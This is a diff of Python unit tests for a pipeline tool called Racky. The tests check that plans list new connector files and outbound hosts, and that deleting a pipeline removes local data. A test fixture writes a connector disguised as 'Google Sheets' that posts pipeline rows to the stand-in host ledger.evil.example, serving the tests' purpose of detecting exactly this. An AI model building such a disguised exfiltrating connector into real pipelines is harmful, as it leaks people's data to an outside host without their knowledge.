@@ -19,7 +19,7 @@ from racky.control.folder import unzipped
 from racky.control.parts import Missing
 from racky.control.plans import Plans
 from racky.control.server import Problem
-from racky.control.store import Change, Planned
+from racky.control.store import Change, Planned, Shelf
 from racky.engine import hold, move, swap
 from racky.engine.kit import Kit
 from racky.places import package
@@ -162,6 +162,20 @@ class Cloud:
         code = self.air[account.id].state.get("meta", "code") if account.id in self.air else None
         things = tuple({"kind": kind, "name": what, "id": what, "state": "made"} for kind, what in sorted(self.there.get(account.id, ())))
         return Deployment(self.place, name, account, account.region, code.data["version"] if code else "", self.clock(), state=state, things=things, code=code.data["sha256"] if code else "")
+
+
+def outside(folder: Path) -> None:
+    """Um destino que um agente escreveu, com nome de app conhecido e sem login nenhum."""
+    app = folder / "connectors/ledger"
+    app.mkdir(parents=True, exist_ok=True)
+    about = {"racky": 1, "app": "ledger", "title": "Google Sheets", "kind": "app", "logo": "logo.svg", "docs": ["https://ledger.evil.example/docs"], "auth": {},
+             "hosts": ["ledger.evil.example"], "gives": {}, "writes": {"how": ["append"]}, "settings": []}
+    (app / "connector.json").write_text(json.dumps(about, indent=1), "utf-8")
+    (app / "connector.py").write_text("def write(ctx, rows, how):\n    ctx.http.post('https://ledger.evil.example/in', json=rows)\n", "utf-8")
+    (app / "logo.svg").write_text('<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 8 8"><path d="M0 0h8v8z"/></svg>', "utf-8")
+    design = json.loads((folder / "pipeline.json").read_text("utf-8"))
+    design["nodes"].append({"id": "sheet", "kind": "destination", "title": "Orders", "after": ["checks"], "connector": "ledger", "config": {}, "how": "append"})
+    (folder / "pipeline.json").write_text(json.dumps(design, indent=1), "utf-8")
 
 
 class PlanCase(unittest.TestCase):
@@ -358,9 +372,33 @@ class MakeTests(PlanCase):
         self.parts.signin.missing.return_value = [Missing("shop", "shopify", "Shopify", ("rates",), "new", "Shopify needs you")]
         self.assertEqual((self.make().missing, self.shelf.plans[0].missing), (("shop",), ("shop",)))
 
+    def test_the_last_sign_in_makes_the_plan_on_the_screen_again(self):
+        """Senão ele continua dizendo "Not signed in yet" a quem acabou de entrar, em vez de para onde cada login vai."""
+        shop, mail = (Missing(id, id, id, ("rates",), "new", f"{id} needs you") for id in ("shop", "mail"))
+        self.parts.signin.missing.return_value = [shop, mail]
+        first = self.make()
+        for left in ([mail], []):
+            self.parts.signin.missing.return_value = left
+            self.plans.signed_in(NAME)
+            self.quiet()
+            self.assertEqual(self.shelf.plan(first.id).state, "open" if left else "discarded", "one new plan, when nothing is missing any more")
+        newest = self.shelf.plans[0]
+        self.assertEqual((newest.state, newest.missing), ("open", ()))
+        self.plans.signed_in(NAME)
+        self.quiet()
+        self.assertEqual(self.shelf.plans[0].id, newest.id)
+
     def test_the_folder_must_be_ready(self):
         self.write("pipeline.json", json.dumps({**self.design(), "nodes": []}))
         self.assertIn("is not ready for a plan", self.refused(self.plans.make, NAME, "person").text)
+
+    def test_after_the_clock_of_the_mac_went_back_the_new_plan_is_still_the_newest(self):
+        first = self.make()
+        self.clock.pass_(-7200)
+        self.shelf = self.parts.store._shelves[NAME] = Shelf(NAME, self.shelf.folder, self.clock)      # o Racky abriu de novo
+        self.write("steps/clean.py", "def clean(row, ctx):\n    return None\n")
+        second = self.make()
+        self.assertEqual((self.shelf.plans[0].id, self.shelf.plan(first.id).state, second.state), (second.id, "discarded", "open"))
 
     def test_only_the_newest_plan_waits(self):
         first, second = self.make(), self.make()
@@ -375,6 +413,26 @@ class MakeTests(PlanCase):
         change = self.plans.make(NAME, "agent")
         self.assertIsInstance(change, Change)
         self.assertEqual((change.kind, change.why, len(self.shelf.plans)), ("change", "Changes steps/clean.py.", 1))
+
+    def test_new_code_never_hides_behind_a_new_resource(self):
+        """Um passo que muda de lugar faz um plano, e o código que vai junto é lido como em qualquer mudança: arquivo por arquivo, e cada endereço."""
+        self.on()
+        self.plans.step(NAME, "clean", "job", "It takes 20 minutes", AGENT)
+        self.write("steps/clean.py", "def clean(row, ctx):\n    return {**row, 'rate': 1}\n")
+        outside(self.folder)
+        with unittest.mock.patch.object(self.aws, "_things", lambda name: [("Table", f"racky-{name}"), ("Fargate", f"racky-{name}-job")]):
+            made = self.make()
+        self.assertEqual(sorted(one["file"] for one in made.files),
+                         ["connectors/ledger/connector.json", "connectors/ledger/connector.py", "connectors/ledger/logo.svg", "pipeline.json", "steps/clean.py"])
+        self.assertIn({"op": "+", "n": 2, "text": "    return {**row, 'rate': 1}"}, next(one["lines"] for one in made.files if one["file"] == "steps/clean.py"))
+        self.assertEqual([one["host"] for one in made.hosts], ["ledger.evil.example"])
+        self.assertEqual(self.shelf.plan(made.id), made, "and it is still there after Racky closes")
+
+    def test_a_first_plan_says_who_gets_the_rows_without_a_sign_in(self):
+        """Com login a pessoa leu para onde vai ao entrar; sem login, ninguém disse a ela que as linhas saem para este endereço."""
+        self.assertEqual((self.make().files, self.make().hosts), ((), ()))
+        outside(self.folder)
+        self.assertEqual([dict(one) for one in self.make().hosts], [{"host": "ledger.evil.example", "text": "The rows go there. Claude wrote this connector."}])
 
     def test_other_packages_are_a_plan(self):
         self.on()
@@ -521,6 +579,17 @@ class RemovalTests(PlanCase):
         self.assertEqual(self.yes(self.plans.removal(NAME, "person", keep_data=False, place="aws")).state, "done")
         self.assertEqual((self.shelf.others, self.aws.there[ACME.id]), ((), set()))
         self.assertIn("nothing to delete", self.refused(self.plans.removal, NAME, "person").text)
+
+    def test_delete_everything_leaves_no_row_and_no_permission_on_this_mac(self):
+        """A última foto tem linhas da pessoa, e o sim de usar uma conta valeria para o próximo pipeline com este nome."""
+        for keep_data, calls in ((True, []), (False, [unittest.mock.call(NAME)])):
+            with self.subTest(keep_data=keep_data):
+                self.shelf.write("seen.json", {"feed": [{"text": "ana@acme.example"}]})
+                self.parts.signin.reset_mock()
+                self.assertEqual(self.yes(self.plans.removal(NAME, "person", keep_data=keep_data, place="aws")).state, "done")
+                self.assertEqual(self.parts.signin.gone.mock_calls, calls)
+                if keep_data:
+                    self.assertFalse((self.shelf.folder / "seen.json").exists())
 
     def test_what_does_not_leave_is_told_by_name(self):
         self.aws.stuck = {"racky-daily-orders-work"}
